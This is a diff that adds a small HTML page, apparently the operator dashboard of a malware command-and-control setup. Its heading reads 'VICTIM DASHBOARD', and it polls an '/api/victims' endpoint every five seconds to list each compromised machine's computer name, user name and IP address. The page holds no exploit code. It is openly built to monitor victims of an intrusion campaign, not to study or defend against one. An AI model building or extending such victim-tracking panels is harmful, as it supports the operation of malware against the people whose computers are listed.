@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Command Center</title>
+    <style>
+        body { background-color: #121212; color: #00ff00; font-family: monospace; padding: 20px; }
+        .victim { border: 1px solid #333; padding: 10px; margin-bottom: 10px; background: #1e1e1e; }
+        h1 { text-align: center; }
+        #log { height: 500px; overflow-y: scroll; border: 1px solid #333; padding: 10px; }
+    </style>
+</head>
+<body>
+    <h1>VICTIM DASHBOARD</h1>
+    <div id="log"></div>
+
+    <script>
+        // This script fetches new victims from your Render API
+        async function updateLog() {
+            try {
+                const response = await fetch('/api/victims');
+                if (response.ok) {
+                    const victims = await response.json();
+                    const logDiv = document.getElementById('log');
+                    logDiv.innerHTML = ''; 
+                    victims.forEach(v => {
+                        const div = document.createElement('div');
+                        div.className = 'victim';
+                        div.innerText = `PC: ${v.computer} | User: ${v.user} | IP: ${v.ip}`;
+                        logDiv.appendChild(div);
+                    });
+                }
+            } catch (e) {
+                console.log("Waiting for data...");
+            }
+        }
+
+        // Update every 5 seconds
+        setInterval(updateLog, 5000);
+        updateLog();
+    </script>
+</body>
+</html>
